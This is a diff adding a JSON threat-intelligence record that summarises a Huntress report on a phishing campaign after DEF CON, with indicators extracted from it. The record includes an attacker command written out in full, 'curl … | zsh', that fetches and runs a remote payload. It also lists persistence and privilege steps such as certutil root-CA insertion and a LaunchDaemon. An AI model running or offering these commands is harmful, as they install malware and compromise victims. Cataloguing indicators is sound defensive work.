@@ -1,0 +1,66 @@
+{
+ "id": "2026-08-19-huntress-post-def-con-phishing-uses-malicious-google-doc-to-deliver",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Post-DEF CON Phishing Uses Malicious Google Doc to Deliver Malware",
+ "url": "https://www.huntress.com/blog/defcon-phishing-google-doc-malware",
+ "published": "2026-08-19",
+ "summary": "Huntress researcher uncovers post-Black Hat & DEF CON phishing campaign using X DMs & malicious documents to deliver AMOS, NetSupport RAT, and other malware.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -fsSL https://apple-googleapi.com/i | zsh",
+   "program": "curl.exe",
+   "section": "The macOS compromise path"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/lksopo",
+   "section": "The macOS compromise path"
+  },
+  {
+   "kind": "file",
+   "platform": "macos",
+   "raw": "/Library/LaunchDaemons/com.xdivcmp.plist",
+   "section": "The macOS compromise path"
+  },
+  {
+   "kind": "command",
+   "platform": "macos",
+   "raw": "launchctl bootstrap",
+   "program": "launchctl",
+   "section": "The macOS compromise path"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Start-Process -Verb RunAs",
+   "section": "Stage three"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -addstore -f ROOT",
+   "program": "certutil.exe",
+   "section": "Payload two: a certificate authority on the victim"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SYSTEM\\...\\Services\\nskbfltr",
+   "truncated": true,
+   "section": "Tying it all together"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\drivers\\nskbfltr.sys",
+   "section": "Tying it all together"
+  }
+ ]
+}
